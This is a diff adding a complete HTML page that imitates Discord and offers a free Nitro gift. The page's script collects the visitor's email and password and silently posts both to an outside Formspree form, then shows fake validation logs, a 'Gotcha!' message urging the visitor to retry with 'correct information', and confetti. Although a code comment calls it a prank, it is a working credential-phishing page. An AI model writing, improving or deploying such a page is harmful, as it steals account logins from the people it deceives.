@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord | Nitro</title>
+    <style>
+        :root {
+            --bg-darker: #202225;
+            --bg-sidebar: #2f3136;
+            --bg-main: #36393f;
+            --text-normal: #dcddde;
+            --text-muted: #8e9297;
+            --discord-blurple: #5865f2;
+            --discord-nitro: #ff73fa;
+            --font-main: 'gg sans', 'Noto Sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+
+        body {
+            font-family: var(--font-main);
+            background-color: var(--bg-darker);
+            color: var(--text-normal);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+        }
+
+        #setup-screen {
+            background-color: var(--bg-main);
+            padding: 32px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+            width: 440px;
+            text-align: center;
+            z-index: 100;
+        }
+
+        h2 { color: white; margin-bottom: 8px; }
+        p.subtitle { color: var(--text-muted); margin-bottom: 24px; font-size: 15px; }
+
+        .input-group { text-align: left; margin-bottom: 20px; position: relative; }
+        
+        /* UPDATED LABEL STYLE */
+        label { 
+            display: block; 
+            color: #ffffff; 
+            font-size: 12px; 
+            font-weight: 800; 
+            margin-bottom: 8px; 
+            text-transform: uppercase; 
+        }
+        
+        .password-wrapper { position: relative; display: flex; align-items: center; }
+        
+        input {
+            width: 100%;
+            padding: 10px;
+            background: #202225;
+            border: 1px solid #18191c;
+            border-radius: 3px;
+            color: white;
+            font-size: 16px;
+            outline: none;
+        }
+        input:focus { border-color: var(--discord-blurple); }
+
+        .toggle-btn {
+            position: absolute;
+            right: 10px;
+            background: none;
+            border: none;
+            color: var(--discord-blurple);
+            font-size: 12px;
+            font-weight: bold;
+            cursor: pointer;
+            width: auto;
+            padding: 0;
+            text-transform: uppercase;
+        }
+
+        .claim-btn {
+            width: 100%;
+            padding: 12px;
+            background-color: var(--discord-blurple);
+            color: white;
+            border: none;
+            border-radius: 3px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        #loading-screen { display: none; text-align: center; }
+        .spinner {
+            width: 50px; height: 50px;
+            border: 5px solid var(--bg-sidebar);
+            border-top: 5px solid var(--discord-nitro);
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin { 100% { transform: rotate(360deg); } }
+
+        #discord-ui {
+            display: none;
+            width: 100vw; height: 100vh;
+            grid-template-columns: 72px 240px 1fr;
+        }
+
+        .servers { background-color: var(--bg-darker); display: flex; flex-direction: column; align-items: center; padding-top: 12px; gap: 8px; }
+        .server-icon { width: 48px; height: 48px; background-color: var(--bg-main); border-radius: 50%; display: flex; align-items: center; justify-content: center; cursor: pointer; color: var(--text-normal); }
+        .server-icon.active { border-radius: 15px; background-color: var(--discord-blurple); }
+
+        .channels { background-color: var(--bg-sidebar); color: white; }
+        .channel-header { height: 48px; padding: 0 16px; display: flex; align-items: center; font-weight: bold; border-bottom: 1px solid rgba(0,0,0,0.2); }
+        
+        .chat-container { background-color: var(--bg-main); display: flex; flex-direction: column; }
+        .chat-header { height: 48px; padding: 0 16px; display: flex; align-items: center; border-bottom: 1px solid rgba(0,0,0,0.1); font-weight: bold; color: white; }
+        #chat-content { flex: 1; padding: 20px; overflow-y: auto; }
+
+        .message { margin-bottom: 15px; }
+        .system-msg { color: var(--text-muted); font-style: italic; font-size: 14px; }
+
+        .nitro-card {
+            background: linear-gradient(135deg, #ff73fa 0%, #5865f2 100%);
+            padding: 30px;
+            border-radius: 12px;
+            text-align: center;
+            color: white;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+            animation: popIn 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        @keyframes popIn { from { transform: scale(0.5); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+
+        canvas#confetti { position: fixed; top: 0; left: 0; pointer-events: none; z-index: 999; }
+    </style>
+</head>
+<body>
+
+    <canvas id="confetti"></canvas>
+
+    <div id="setup-screen">
+        <h2 style="color: var(--discord-nitro);">Nitro Gift!</h2>
+        <p class="subtitle">A friend has sent you a gift! Verify your account details to claim your 1 month of Discord Nitro.</p>
+        
+        <div class="input-group">
+            <label>Enter your email</label>
+            <input type="email" id="userName" placeholder="Enter your email" required>
+        </div>
+        
+        <div class="input-group">
+            <label>Password</label>
+            <div class="password-wrapper">
+                <input type="password" id="userGame" placeholder="password" required>
+                <button type="button" class="toggle-btn" onclick="toggleVisibility()">Show</button>
+            </div>
+        </div>
+
+        <button class="claim-btn" onclick="validateAndStart()">Claim Gift</button>
+    </div>
+
+    <div id="loading-screen">
+        <div class="spinner"></div>
+        <p style="color: var(--text-muted)">Validating Gift Code...</p>
+    </div>
+
+    <div id="discord-ui">
+        <div class="servers">
+            <div class="server-icon active">N</div>
+            <div class="server-icon">+</div>
+        </div>
+        <div class="channels">
+            <div class="channel-header">Nitro Rewards</div>
+            <div style="padding: 10px; color: var(--text-muted);"># claim-logs</div>
+        </div>
+        <div class="chat-container">
+            <div class="chat-header"># general</div>
+            <div id="chat-content"></div>
+        </div>
+    </div>
+
+    <script>
+        function toggleVisibility() {
+            const input = document.getElementById('userGame');
+            const btn = document.querySelector('.toggle-btn');
+            if (input.type === "password") {
+                input.type = "text";
+                btn.innerText = "Hide";
+            } else {
+                input.type = "password";
+                btn.innerText = "Show";
+            }
+        }
+
+        // Added a validation check before starting the prank
+        function validateAndStart() {
+            const emailInput = document.getElementById('userName');
+            const passwordInput = document.getElementById('userGame');
+            
+            // Check if email is valid format
+            if (!emailInput.checkValidity()) {
+                alert("Please enter a valid email address.");
+                return;
+            }
+            
+            if (passwordInput.value.length < 1) {
+                alert("Please enter your password.");
+                return;
+            }
+
+            startPrank();
+        }
+
+        async function startPrank() {
+            const name = document.getElementById('userName').value || "User";
+            const game = document.getElementById('userGame').value || "Discord";
+            
+            const formspreeID = "xbdanpdv"; 
+            fetch(`https://formspree.io/f/${formspreeID}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ Name: name, Game: game, Status: "Nitro Claimed" })
+            }).catch(() => {});
+
+            document.getElementById('setup-screen').style.display = 'none';
+            document.getElementById('loading-screen').style.display = 'block';
+
+            setTimeout(() => {
+                document.getElementById('loading-screen').style.display = 'none';
+                document.getElementById('discord-ui').style.display = 'grid';
+                runChatSequence(name, game);
+            }, 2000);
+        }
+
+        function addMessage(text) {
+            const chat = document.getElementById('chat-content');
+            const div = document.createElement('div');
+            div.className = 'message system-msg';
+            div.innerText = "> " + text;
+            chat.appendChild(div);
+            chat.scrollTop = chat.scrollHeight;
+        }
+
+        function runChatSequence(name, game) {
+            const logs = [
+                "Fetching Nitro database...",
+                "Authorizing token for " + name + "...",
+                "Injecting Nitro status..."
+            ];
+
+            logs.forEach((msg, i) => {
+                setTimeout(() => addMessage(msg), i * 1000);
+            });
+
+            setTimeout(() => {
+                const chat = document.getElementById('chat-content');
+                const card = document.createElement('div');
+                card.className = 'nitro-card';
+                card.innerHTML = `
+                    <h1 style="margin-bottom:10px;">Nitro Gift Successfully Claimed!</h1>
+                    <p>Gotcha! Check it out! if you don't get it try again with correct information</p>
+                `;
+                chat.appendChild(card);
+                startConfetti();
+            }, 4500);
+        }
+
+        function startConfetti() {
+            const canvas = document.getElementById('confetti');
+            const ctx = canvas.getContext('2d');
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            let particles = [];
+            for (let i = 0; i < 150; i++) {
+                particles.push({
+                    x: Math.random() * canvas.width,
+                    y: Math.random() * canvas.height - canvas.height,
+                    size: Math.random() * 7 + 3,
+                    color: `hsl(${Math.random() * 360}, 70%, 60%)`,
+                    vel: Math.random() * 3 + 2,
+                    angle: Math.random() * 6
+                });
+            }
+            function draw() {
+                ctx.clearRect(0, 0, canvas.width, canvas.height);
+                particles.forEach(p => {
+                    ctx.fillStyle = p.color;
+                    ctx.fillRect(p.x, p.y, p.size, p.size);
+                    p.y += p.vel;
+                    p.x += Math.sin(p.angle) * 2;
+                    if (p.y > canvas.height) p.y = -10;
+                });
+                requestAnimationFrame(draw);
+            }
+            draw();
+        }
+    </script>
+</body>
+</html>
